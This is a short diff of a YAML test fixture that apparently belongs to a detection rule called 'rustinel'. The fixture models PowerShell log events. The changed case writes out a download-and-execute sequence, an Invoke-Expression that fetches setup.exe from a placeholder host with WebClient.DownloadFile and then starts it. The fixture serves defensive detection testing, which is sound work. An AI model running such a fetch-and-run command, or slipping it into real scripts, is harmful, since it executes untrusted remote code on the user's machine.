@@ -75,5 +75,5 @@ rustinel:
         Payload: 'ParameterBinding(Invoke-RestMethod): name="Uri"; value="https://example.test/api/v1/status"'
     - reason: "download and run on separate lines of an argument"
       fields:
-        ContextInfo: "Host Application = powershell.exe -File C:\\Scripts\\update.ps1\r\nCommand Name = Start-Process"
-        Payload: "ParameterBinding(Invoke-WebRequest): name=\"OutFile\"; value=\"https://example.test/setup.exe\"\r\nCommandInvocation(Start-Process): \"Start-Process\""
+        ContextInfo: "Host Application = powershell.exe -File C:\\Scripts\\update.ps1\r\nCommand Name = Invoke-Expression"
+        Payload: "ParameterBinding(Invoke-Expression): name=\"Command\"; value=\"$wc.DownloadFile('https://example.test/setup.exe','setup.exe')\r\nStart-Process setup.exe\""
